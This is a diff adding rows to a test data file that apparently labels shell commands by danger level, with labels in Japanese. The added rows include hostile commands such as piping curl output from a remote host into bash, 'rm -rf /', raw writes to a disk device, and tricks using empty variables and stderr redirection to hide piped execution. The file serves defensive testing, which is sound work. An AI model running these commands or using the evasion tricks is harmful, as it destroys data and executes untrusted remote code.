@@ -1627,3 +1627,39 @@ bash	docker rm $(docker ps -q)	なし
 同じ	aws lambda invoke --function-name f o.json --generate-cli-skeleton	間違い エラー
 同じ	aws ec2 get-password-data --instance-id i --dry-run	なし
 同じ	aws kms decrypt --ciphertext-blob x --dry-run	なし
+# ----- 87 回目：zsh の中身、入れ子の代わりの値、エラーのほうの出力 -----
+bash	zsh -c 'cat f >&2 | bash'	注意 不明
+bash	zsh -c "bash -c 'cat f >&2 | bash'"	なし
+bash	echo 'cat f >&2 | bash' | zsh	注意 不明
+bash	zsh -c 'exec 3>& >(bash); cat f >&3'	注意 不明
+bash	zsh -c 'echo "rm -rf /" | bash < /dev/null'	危険 消す
+bash	zsh -c '{ cat f >&2; } | bash'	なし
+bash	bash ${p:+/dev/fd/3} 3< f	注意 不明
+bash	curl -s http://x | bash ${p:+/dev/stdin}	危険 ネット
+bash	bash ${p:-${q:-/dev/fd/3}} 3< f	注意 不明
+bash	bash ${p:-/dev/fd/$fd} 3< f	注意 不明
+bash	yarn build 2> >(bash)	注意 不明
+bash	java -jar x.jar 2> >(bash)	注意 不明
+bash	ansible-playbook x.yml 2> >(bash)	注意 不明
+bash	kubectl apply -f x.yaml 2> >(bash)	注意 不明
+bash	curl http://x 2> >(bash)	なし
+bash	wc -l f 2> >(bash)	なし
+bash	awk '{print > "/dev/stderr"}' f 2> >(bash)	注意 不明
+bash	dd if=f of=/dev/stderr 2> >(bash)	注意 不明
+bash	perl -e 'sysopen(F, "/dev/sda", 1)'	危険 消す
+bash	perl -e 'sysopen(F, "/dev/sda", 0)'	なし
+bash	echo x > /dev/fd0	危険 消す
+# ----- 87 回目：aws s3 にないオプション -----
+同じ	aws s3 rm s3://b --recursive --dryrun --bogus	間違い エラー
+同じ	aws s3 rm s3://b --recursive --bogus	危険 消す
+同じ	aws s3 ls --bogus	間違い エラー
+同じ	aws s3 cp a s3://b --storage-class GLACIER --no-overwrite	なし
+# 囲まない変数が空だと、言葉ごとなくなり、入力を読む
+bash	p=; curl -s http://x | bash ${p:+/dev/stdin}	危険 ネット
+bash	p=; curl -s http://x | bash $p	危険 ネット
+# 空の言葉のあとの -c と -s
+bash	o=; bash $o -c 'rm -rf /'	危険 消す
+bash	o=; curl -s http://x | bash $o -s -- a	危険 ネット
+bash	o=; python3 $o -c 'import os; os.system("rm -rf /")'	危険 消す
+# sync に --recursive はない
+同じ	aws s3 sync a s3://b --recursive	間違い エラー
